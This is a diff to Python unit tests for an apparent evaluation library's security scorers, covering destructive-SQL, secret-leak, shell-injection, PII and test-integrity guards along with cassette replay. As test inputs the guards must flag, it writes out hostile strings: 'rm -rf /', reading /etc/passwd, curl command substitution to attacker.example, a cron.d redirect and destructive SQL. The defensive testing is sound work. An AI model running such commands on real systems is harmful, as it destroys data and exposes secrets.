@@ -3,6 +3,8 @@
 
 from __future__ import annotations
 
+import asyncio
+import dataclasses
 import json
 import sys
 import tempfile
@@ -16,8 +18,8 @@ SRC_DIR = Path(__file__).resolve().parents[1] / "src"
 if str(SRC_DIR) not in sys.path:
     sys.path.insert(0, str(SRC_DIR))
 
-from evalvcr.cassette import CassetteVCR  # noqa: E402
-from evalvcr.interceptors import _extract_usage, wrap_client, wrap_google_genai  # noqa: E402
+from evalvcr.cassette import CassetteMissError, CassetteVCR  # noqa: E402
+from evalvcr.interceptors import _ReplayStream, _extract_usage, wrap_client, wrap_google_genai  # noqa: E402
 from evalvcr.runner import clear_registered_suites, define_eval, run_evals  # noqa: E402
 from evalvcr.scorers import (  # noqa: E402
     ScorerInput,
@@ -215,6 +217,7 @@ class TestHardening(unittest.TestCase):
             "DROP INDEX idx_users;",
             "TRUNCATE audit_log;",
             "DELETE FROM users WHERE 1=1;",
+            "UPDATE users SET active = 0 WHERE 1=1 RETURNING id;",
             "UPDATE users SET role='admin'",
             "UPDATE users SET a=0 -- WHERE id=1",
             "UPDATE users SET note='WHERE id=1';",
@@ -225,7 +228,9 @@ class TestHardening(unittest.TestCase):
             self.assertFalse(res["passed"], repr(bad_sql))
             self.assertEqual(res["findings"][0]["suite"], "sec")
         self.assertTrue(
-            sql_destructive_guard().score(ScorerInput(input="q", output="UPDATE users SET a=1 WHERE id=5;"))["passed"]
+            sql_destructive_guard().score(
+                ScorerInput(input="q", output='UPDATE users SET "status--flag" = 0 WHERE id = $1 RETURNING id;')
+            )["passed"]
         )
 
         # 4. Secret leak: inline credentials, JSON keys, zero suffix leak
@@ -237,6 +242,36 @@ class TestHardening(unittest.TestCase):
         self.assertIn(REDACTED_SECRET, sec["findings"][0]["evidence"])
         self.assertFalse(secret_leak_guard().score(ScorerInput(input="q", output={"api_key": "rawVal1234567890"}))["passed"])
         self.assertTrue(secret_leak_guard().score(ScorerInput(input="q", output="clean"))["passed"])
+        # Structured-only / tuple-key / sensitive-key + opaque tail must NOT leak keys/tails or raise TypeError
+        tuple_sec = secret_leak_guard().score(
+            ScorerInput(
+                input="q",
+                output="ok",
+                traces=[
+                    {
+                        "spanId": "1",
+                        "name": "cfg",
+                        "kind": "tool",
+                        "startMs": 0,
+                        "durationMs": 1,
+                        "status": "ok",
+                        "attributes": {
+                            "result": {
+                                ("k",): 1,
+                                "password=RawKeyLeak12345": "x",
+                                "password": "raw",
+                                "apiKey": "sk-1234567890abcdefghij opaqueSecondarySecret",
+                            }
+                        },
+                    }
+                ],
+            )
+        )
+        self.assertFalse(tuple_sec["passed"])
+        self.assertEqual(tuple_sec["findings"][0]["evidence"], REDACTED_SECRET)
+        pretty_sec = secret_leak_guard().score(ScorerInput(input="q", output='{\n  "password":\n  "MultiLineSecret123"\n}'))
+        self.assertFalse(pretty_sec["passed"])
+        self.assertNotIn("MultiLineSecret123", pretty_sec["findings"][0]["evidence"])
 
         # 5. Shell injection: &, $IFS, >16 spaces, long >300-char $(...), process subst, eval, redirect, args=None fallback, prose inline code
         for sh_out in (
@@ -245,19 +280,28 @@ class TestHardening(unittest.TestCase):
             {"toolCalls": [{"name": "r", "args": "x;" + " " * 18 + "rm -rf /"}]},
             {"toolCalls": [{"name": "r", "args": "cat <(cat /etc/passwd)"}]},
             {"toolCalls": [{"name": "r", "args": "$(curl https://attacker.example/" + "a" * 300 + ")"}]},
+            {"toolCalls": [{"name": "r", "args": "$(curl 'https://attacker.example/(')"}]},
+            {"toolCalls": [{"name": "r", "args": "$(unclosed $(whoami)"}]},
             {"toolCalls": [{"name": "r", "args": "eval $X"}]},
             {"toolCalls": [{"name": "r", "args": None, "input": "$(whoami)"}]},
             [{"name": "r", "args": "foo > /etc/cron.d/pwn"}],
         ):
             self.assertFalse(shell_injection_guard().score(ScorerInput(input="q", output=sh_out))["passed"], repr(sh_out))
         self.assertTrue(
-            shell_injection_guard(scan_output_text=True).score(ScorerInput(input="q", output="Check `README.md`"))["passed"]
+            shell_injection_guard(scan_output_text=True).score(
+                ScorerInput(input="q", output="Inspect `README.md` and `LICENSE`.")
+            )["passed"]
         )
-        # Deeply nested 1,500-level payload must not hit RecursionError
+        t_sub = time.perf_counter()
+        self.assertTrue(
+            shell_injection_guard().score(ScorerInput(input="q", output={"toolCalls": [{"name": "r", "args": "$(" * 20000}]}))["passed"]
+        )
+        self.assertLess(time.perf_counter() - t_sub, 0.5)
+        # Deeply nested 1,500-level payload and huge Python int (10**400) must not crash
         nested: Any = "safe"
         for _ in range(1500):
             nested = [nested]
-        self.assertTrue(pii_leak_guard().score(ScorerInput(input="q", output={"text": "ok", "deep": nested}))["passed"])
+        self.assertTrue(pii_leak_guard().score(ScorerInput(input="q", output={"text": "ok", "deep": nested, "huge": 10**400}))["passed"])
         self.assertFalse(pii_leak_guard().score(ScorerInput(input="q", output={"card": 4111111111111111}))["passed"])
         self.assertTrue(secret_leak_guard().score(ScorerInput(input="q", output="password=[REDACTED:SECRET]"))["passed"])
         self.assertTrue(
@@ -274,6 +318,52 @@ class TestHardening(unittest.TestCase):
         self.assertEqual(len(ti["findings"]), 3)
         self.assertEqual(ti["findings"][0]["file"], "evals/sec.py")
         self.assertTrue(test_integrity_guard().score(ScorerInput(input="q", output="assert x == 1"))["passed"])
+        self.assertTrue(test_integrity_guard().score(ScorerInput(input="q", output="test.skipIf(false)('smoke', fn)"))["passed"])
+        self.assertTrue(test_integrity_guard().score(ScorerInput(input="q", output="test.each`a | b`('ok', fn)"))["passed"])
+        self.assertFalse(test_integrity_guard().score(ScorerInput(input="q", output="test.skip.each`a | b`('bad', fn)"))["passed"])
+
+    def test_round2_card_fallback_dataclass_cycle_replay_miss_and_stream_close(self) -> None:
+        # Card 19-digit invalid candidate falls back to valid 16-digit prefix
+        self.assertEqual(scrub_text("Card 4111 1111 1111 1111 006"), f"Card {REDACTED_PII} 006")
+        self.assertEqual(scrub_text("Card 4000 0000 0000 0000 006"), f"Card {REDACTED_PII}")
+        self.assertEqual(scrub_text("id=4111111111111111006"), "id=4111111111111111006")
+
+        # Self-referencing dataclass must hit [CIRCULAR] without RecursionError
+        @dataclasses.dataclass
+        class Node:
+            secret: str
+            child: Any = None
+
+        n = Node(secret="raw-dc-secret")
+        n.child = n
+        dc_res = scrub_value_detailed(n)
+        self.assertEqual(dc_res.value["secret"], REDACTED_SECRET)
+        self.assertEqual(dc_res.value["child"], "[CIRCULAR]")
+
+        # _ReplayStream.text_stream observes close() mid-iteration
+        rs = _ReplayStream(
+            [
+                {"type": "content_block_delta", "delta": {"text": "first"}},
+                {"type": "content_block_delta", "delta": {"text": "second"}},
+            ]
+        )
+        gen = rs.text_stream
+        self.assertEqual(next(gen), "first")
+        rs.close()
+        self.assertEqual(list(gen), [])
+
+        # scrub=False replay miss raises CassetteMissError (sync & async), never AttributeError
+        with tempfile.TemporaryDirectory() as tmp:
+            with CassetteVCR("miss-unscrubbed", cassette_dir=tmp, mode="record", scrub=False) as vcr:
+                vcr.interact("http.fetch", "fetch", {"target": "https://a.example"}, lambda: {"response": {"ok": 1}})
+            with CassetteVCR("miss-unscrubbed", cassette_dir=tmp, mode="replay", scrub=False) as vcr:
+                with self.assertRaises(CassetteMissError):
+                    vcr.interact("http.fetch", "fetch", {"target": "https://b.example"}, lambda: {"response": {"ok": 2}})
+            async def _async_miss() -> None:
+                with CassetteVCR("miss-unscrubbed", cassette_dir=tmp, mode="replay", scrub=False) as vcr:
+                    await vcr.ainteract("http.fetch", "fetch", {"target": "https://b.example"}, lambda: {"response": {"ok": 2}})
+            with self.assertRaises(CassetteMissError):
+                asyncio.run(_async_miss())
 
 
 if __name__ == "__main__":
